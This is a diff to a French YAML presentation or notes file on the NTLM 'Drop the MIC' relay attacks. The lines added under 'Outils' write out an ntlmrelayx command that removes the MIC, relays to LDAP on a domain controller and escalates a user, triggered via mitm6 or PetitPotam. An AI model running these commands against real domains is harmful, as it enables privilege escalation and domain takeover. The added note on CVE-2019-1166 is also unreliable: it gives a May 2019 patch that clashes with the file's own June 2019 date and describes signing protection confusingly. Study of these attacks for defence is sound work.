@@ -36,4 +36,6 @@ sections:
       - "**Parade** : mises à jour de juin 2019, signature LDAP."
   - titre: Outils
     points:
-      - "`ntlmrelayx.py --remove-mic`"
+
+      - "`ntlmrelayx.py --remove-mic -t ldap://dc01.domaine.lab --escalate-user utilisateur` — le MIC retiré, l'authentification relayée passe malgré la protection CVE-2019-1040 ; déclencher avec `mitm6 -d domaine.lab` ou PetitPotam."
+      - "La variante Drop-the-MIC 2 (CVE-2019-1166) : `ntlmrelayx.py --remove-mic` accepte aussi les relais depuis des comptes protégés par la signature NTLM ; à réserver aux DC sans le correctif de mai 2019."
